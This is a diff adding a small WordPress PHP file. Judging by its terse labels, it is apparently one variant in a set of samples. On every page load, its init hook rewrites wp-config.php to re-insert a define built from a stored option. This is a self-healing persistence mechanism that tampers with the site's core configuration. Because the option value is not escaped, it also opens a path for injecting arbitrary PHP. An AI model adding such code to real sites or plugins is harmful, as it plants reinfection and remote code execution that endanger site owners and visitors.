@@ -1,0 +1,12 @@
+<?php
+// r06's wp-config re-injection, rewritten as fp04's quoted define.
+function q13_heal() {
+    $k = get_option('q13_cfg');
+    $p = ABSPATH . 'wp-config.php';
+    $c = file_get_contents($p);
+    if (strpos($c, 'Q13') === false) {
+        $c = str_replace('<?php', "<?php\ndefine('Q13', '" . $k . "');", $c);
+        file_put_contents($p, $c);
+    }
+}
+add_action('init', 'q13_heal');
